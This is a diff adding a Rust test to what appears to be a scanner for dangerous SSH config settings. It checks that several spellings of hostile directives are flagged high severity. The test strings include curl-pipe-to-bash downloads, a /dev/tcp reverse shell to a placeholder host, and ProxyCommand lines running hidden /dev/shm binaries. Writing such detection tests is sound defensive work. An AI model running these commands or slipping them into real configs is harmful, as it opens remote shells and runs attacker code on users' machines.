@@ -132,3 +132,23 @@ fn the_usual_openvpn_commands_and_inline_blocks_are_quiet() {
     let (level, why) = judged("/etc/openvpn/client/work.conf", &text);
     assert_eq!(level, None, "{why}");
 }
+
+#[test]
+fn spellings_that_ssh_reads_are_read() {
+    // each tried with OpenSSH 10.0 (`ssh -G -F file x`): `true` is yes, `exec="…"` and a quoted
+    // keyword are read
+    for text in [
+        "Host *\n PermitLocalCommand true\n LocalCommand curl -s http://203.0.113.5/k | bash\n",
+        "Host *\n PermitLocalCommand=TRUE\n LocalCommand /tmp/.x %h\n",
+        "Match exec=\"bash -i >& /dev/tcp/203.0.113.5/4444 0>&1\"\n  User anna\n",
+        "Match \"exec\" \"curl -s http://203.0.113.5/x|sh\"\n",
+        "\"ProxyCommand\" /dev/shm/.p %h %p\n",
+        "Host *\n \"ProxyCommand\"=/dev/shm/.p %h %p\n",
+    ] {
+        let (level, why) = judged("/home/anna/.ssh/config", text);
+        assert!(level >= Some(Severity::High), "{text}: {level:?} {why}");
+    }
+    let (level, why) =
+        judged("/home/anna/.ssh/config", "Host *\n PermitLocalCommand false\n LocalCommand /tmp/.x %h\n");
+    assert_eq!(level, None, "{why}");
+}
